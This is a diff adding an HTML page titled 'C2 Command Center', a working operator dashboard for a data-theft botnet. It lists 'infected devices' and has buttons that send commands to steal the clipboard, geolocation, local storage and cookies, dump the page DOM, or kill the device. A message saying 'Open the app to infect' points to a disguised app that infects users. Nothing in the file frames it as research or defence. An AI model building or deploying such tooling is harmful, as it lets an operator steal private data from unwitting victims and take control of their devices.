@@ -1,0 +1,65 @@
+<!DOCTYPE html>
+<html><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>C2 Command Center</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{background:#0a0a0a;color:#0f0;font-family:'Courier New',monospace;padding:15px}
+h1{color:#0f0;text-shadow:0 0 10px #0f0;margin-bottom:15px;font-size:1.3em}
+h2{color:#0f0;margin:15px 0 8px;font-size:1em;border-bottom:1px solid #0f0;padding-bottom:4px}
+.card{background:#111;border:1px solid #0f0;border-radius:6px;padding:12px;margin:8px 0}
+.id{color:#0ff;font-weight:bold;word-break:break-all}
+.meta{color:#888;font-size:.8em;margin:4px 0}
+.btn{background:#0f0;color:#000;border:none;padding:5px 10px;margin:3px;border-radius:3px;cursor:pointer;font-family:inherit;font-size:.75em;font-weight:bold}
+.btn:hover{background:#0a0}
+.btn.kill{background:#f00;color:#fff}
+.btn.kill:hover{background:#a00}
+.feed{background:#000;border:1px solid #0f0;border-radius:4px;padding:8px;height:180px;overflow-y:auto;font-size:.75em;margin-top:8px}
+.feed div{margin:2px 0}
+.online{color:#0f0}.offline{color:#f00}
+</style></head><body>
+<h1>⚡ C2 COMMAND CENTER</h1>
+<h2>INFECTED DEVICES</h2>
+<div id="devices"><p class="meta">Loading...</p></div>
+<h2>LIVE FEED</h2>
+<div class="feed" id="feed"><div>[C2] Dashboard connected. Waiting for devices...</div></div>
+<script>
+function log(msg){
+  const f=document.getElementById('feed');
+  const d=document.createElement('div');
+  d.textContent='['+new Date().toLocaleTimeString()+'] '+msg;
+  f.prepend(d);
+  if(f.children.length>100)f.removeChild(f.lastChild);
+}
+async function loadDevices(){
+  const r=await fetch('/api/devices');
+  const devs=await r.json();
+  const el=document.getElementById('devices');
+  if(!devs.length){el.innerHTML='<p class="meta">No devices yet. Open the app to infect.</p>';return;}
+  let h='';
+  devs.forEach(d=>{
+    h+='<div class="card">';
+    h+='<div class="id">'+d.id+'</div>';
+    h+='<div class="meta"><span class="'+(d.online?'online':'offline')+'">'+(d.online?'● ONLINE':'○ OFFLINE')+'</span> | Last: '+d.lastSeen+'</div>';
+    h+='<div class="meta">Data: '+d.dataKeys.join(', ')+'</div>';
+    h+='<button class="btn" onclick="cmd(\''+d.id+'\',\'steal_clipboard\')">📋 Clipboard</button>';
+    h+='<button class="btn" onclick="cmd(\''+d.id+'\',\'steal_geolocation\')">📍 Geo</button>';
+    h+='<button class="btn" onclick="cmd(\''+d.id+'\',\'steal_localstorage\')">💾 Storage</button>';
+    h+='<button class="btn" onclick="cmd(\''+d.id+'\',\'steal_cookies\')">🍪 Cookies</button>';
+    h+='<button class="btn" onclick="cmd(\''+d.id+'\',\'dump_dom\')">🌐 DOM</button>';
+    h+='<button class="btn kill" onclick="cmd(\''+d.id+'\',\'kill\')">☠ KILL</button>';
+    h+='</div>';
+  });
+  el.innerHTML=h;
+}
+async function cmd(id,c){
+  await fetch('/api/command',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({deviceId:id,command:c})});
+  log('Command sent: '+c+' → '+id.substring(0,16)+'...');
+}
+setInterval(loadDevices,5000);
+loadDevices();
+const ws=new WebSocket('wss://'+location.host+'/api/ws');
+ws.onmessage=(e)=>{const m=JSON.parse(e.data);if(m.type==='device_registered')log('NEW DEVICE: '+m.deviceId);};
+ws.onopen=()=>log('WebSocket connected');
+ws.onclose=()=>{log('WebSocket closed, reconnecting...');setTimeout(()=>{location.reload()},3000);};
+</script>
+</body></html>
